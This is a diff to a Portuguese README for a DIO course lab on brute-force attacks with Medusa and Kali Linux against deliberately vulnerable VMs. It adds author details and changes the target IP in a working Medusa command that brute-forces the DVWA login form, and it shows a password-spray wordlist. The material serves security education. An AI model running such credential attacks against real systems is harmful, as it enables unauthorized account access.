@@ -1,5 +1,7 @@
 # 🐉🐧 Desafio DIO - Ataque de Força Bruta com Medusa e Kali Linux
-
+**Autor:** Vitor Oliveira  
+**Plataforma:** DIO (Digital Innovation One)  
+**Projeto:** Laboratório de Segurança Ofensiva
 ## Introdução
 
 Este projeto foi desenvolvido como parte do desafio proposto pela DIO, com foco na compreensão e aplicação de técnicas de força bruta utilizando o Kali Linux e a ferramenta Medusa em um ambiente controlado. O objetivo principal foi explorar as etapas de reconhecimento, enumeração e validação de credenciais em serviços vulneráveis, utilizando máquinas virtuais configuradas exclusivamente para fins educacionais.
@@ -133,7 +135,7 @@ echo -e "123456\npassword\nWelcome123\nmsfadmin" > senhas_spray.txt
 Nesta etapa foi utilizado o módulo HTTP do Medusa para automatizar tentativas de autenticação na aplicação DVWA.
 
 ```bash
-medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http \
+medusa -h 192.168.0.204 -U users.txt -P pass.txt -M http \
 -m PAGE:'/dvwa/login.php' \
 -m 'FORM:username=^USER^&password=^PASS^&Login=Login' \
 -m 'FAIL:Login failed' -t 6
